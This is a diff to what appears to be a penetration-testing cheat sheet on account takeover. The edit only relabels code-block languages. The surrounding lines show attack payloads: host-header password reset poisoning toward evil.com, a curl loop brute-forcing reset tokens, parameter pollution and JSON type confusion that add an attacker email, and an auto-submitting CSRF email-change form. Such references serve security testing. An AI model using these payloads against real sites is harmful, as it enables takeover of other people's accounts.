@@ -40,7 +40,7 @@ Account takeover occurs when a user can gain control of another account through 
 <summary>Password Reset Poisoning (Host Header)</summary>
 
 {% code title="classic reset poisoning" overflow="wrap" %}
-```text
+```http
 POST /reset HTTP/1.1
 Host: evil.com
 
@@ -49,14 +49,14 @@ email=victim@target.com
 {% endcode %}
 
 {% code title="header-spoofing variant" overflow="wrap" %}
-```text
+```http
 Host: target.com
 X-Forwarded-Host: evil.com
 ```
 {% endcode %}
 
 {% code title="Host parser confusion" overflow="wrap" %}
-```text
+```http
 Host: target.com:@evil.com
 Host: target.com\nHost: evil.com
 ```
@@ -102,7 +102,7 @@ Request 3+ tokens and diff them (sequential, timestamp, or short numeric)
 {% endcode %}
 
 {% code title="OTP brute force" overflow="wrap" %}
-```text
+```bash
 for i in $(seq 0 9999); do curl -s "$URL/reset?token=$(printf '%04d' $i)" ...; done
 ```
 {% endcode %}
@@ -132,7 +132,7 @@ email=victim@target.com&email=attacker@evil.com
 {% endcode %}
 
 {% code title="JSON type confusion" overflow="wrap" %}
-```text
+```json
 {"email":["victim@target.com","attacker@evil.com"]}
 ```
 {% endcode %}
@@ -246,7 +246,7 @@ Use a leftover 'remember this device' token / backup code on the victim
 <summary>CSRF &amp; Response Manipulation Chains</summary>
 
 {% code title="email-change CSRF" overflow="wrap" %}
-```text
+```html
 <form action=https://target.com/account/email method=POST><input name=email value=attacker@evil.com></form><script>document.forms[0].submit()</script>
 ```
 {% endcode %}
